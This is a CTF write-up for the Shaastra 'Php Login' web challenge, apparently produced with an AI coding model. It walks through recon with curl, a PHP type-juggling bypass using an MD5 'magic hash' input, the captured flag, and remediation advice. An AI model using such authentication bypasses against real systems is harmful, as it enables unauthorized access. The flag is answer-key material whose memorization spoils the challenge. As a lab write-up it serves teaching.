@@ -1,0 +1,96 @@
+========================================================================
+CTF WRITE-UP: web/Php Login (Shaastra)
+========================================================================
+
+Challenge Name : web/Php Login
+Event          : Shaastra
+Points         : 200
+Target URL     : http://34.14.161.157:8084
+Flag Format    : Shaastra{...}
+OpenCode Model : deepseek-v4.1-flash-free (Session: ses_d766dd350ffegLCuYuUSjHCJPv)
+
+------------------------------------------------------------------------
+1. CHALLENGE DESCRIPTION
+------------------------------------------------------------------------
+SHAASTRA LEGACY VAULT — Authentication Node v0.9.4. The system status
+banner brags that encryption is MD5. Maybe that's not just a joke.
+
+------------------------------------------------------------------------
+2. RECONNAISSANCE
+------------------------------------------------------------------------
+1) Fetching the main page with curl.exe:
+   Command:
+     curl.exe -s -i --max-time 30 http://34.14.161.157:8084/
+
+   Key observations from response headers & HTML:
+   - Server       : Apache/2.4.72 (Debian)
+   - X-Powered-By : PHP/8.6.1
+   - Page Title   : Shaastra Vault - Legacy Node
+   - Form         : POST form submitting a single field `password`
+   - HTML Comment : <!-- Dev Note: The system hash is currently set to figure it out. Need to update to bcrypt soon. -->
+   - Status Banner: SYSTEM STATUS: ONLINE | ENCRYPTION: MD5 (DEPRECATED)
+
+2) Testing normal login behavior:
+   Command:
+     curl.exe -s -i --max-time 30 -X POST -d "password=test" http://34.14.161.157:8084/
+   Result:
+     200 OK with alert: "Access Denied! Incorrect password."
+
+3) Checking for exposed source/backup files:
+   Probed common paths (index.php~, index.phps, index.php.bak, .git/HEAD,
+   robots.txt, login.php, admin.php, config.php, .htaccess, phpinfo.php, etc.).
+   All returned 404 (except .htaccess returning 403), confirming no leaked
+   source file was exposed directly.
+
+------------------------------------------------------------------------
+3. VULNERABILITY ANALYSIS
+------------------------------------------------------------------------
+The application runs on PHP (8.6.1) and explicitly warns that MD5 is
+used for authentication. In PHP, when an authentication check compares
+MD5 hashes using loose comparison (`==`) instead of strict comparison
+(`===` or `hash_equals()`):
+
+  if (md5($_POST['password']) == $stored_hash)
+
+If both sides of `==` are strings matching `0e[0-9]+` (starting with `0e`
+followed exclusively by decimal digits), PHP treats both strings as
+scientific-notation numbers equal to `0` (`0 * 10^... = 0`), causing the
+comparison to evaluate to `true` even though the hashes are different.
+
+A classic input whose MD5 hash is a "magic hash" (`0e` followed only by
+digits) is:
+  Input : 240610708
+  MD5   : 0e462097431906509019562988736854
+
+If the server's stored MD5 hash is also a `0e[0-9]+` hash, submitting
+`240610708` bypasses the password check via PHP type juggling.
+
+------------------------------------------------------------------------
+4. EXPLOITATION
+------------------------------------------------------------------------
+A batch test of known MD5 magic-hash payloads was run, followed by a
+targeted request for `password=240610708`:
+
+Command (PowerShell):
+  $r = curl.exe -s -i --max-time 15 -X POST --data-urlencode "password=240610708" http://34.14.161.157:8084/
+  $r | Select-String -Pattern 'HTTP/|Set-Cookie|Access Denied|Shaastra\{|flag|success|Welcome|granted' -CaseSensitive:$false
+
+Response:
+  HTTP/1.1 200 OK
+  <div class="alert alert-success rounded-0" role="alert">
+      Access Granted! Welcome back. Flag: Shaastra{w0w_u_g03_y03r_a45w3r}
+  </div>
+
+------------------------------------------------------------------------
+5. FLAG
+------------------------------------------------------------------------
+Shaastra{w0w_u_g03_y03r_a45w3r}
+
+------------------------------------------------------------------------
+6. REMEDIATION
+------------------------------------------------------------------------
+- Replace MD5 with a modern password hashing algorithm such as
+  `password_hash()` / `password_verify()` (bcrypt or Argon2).
+- Never use loose comparison (`==`) for hash or secret checks; use
+  `hash_equals()` or `===`.
+========================================================================
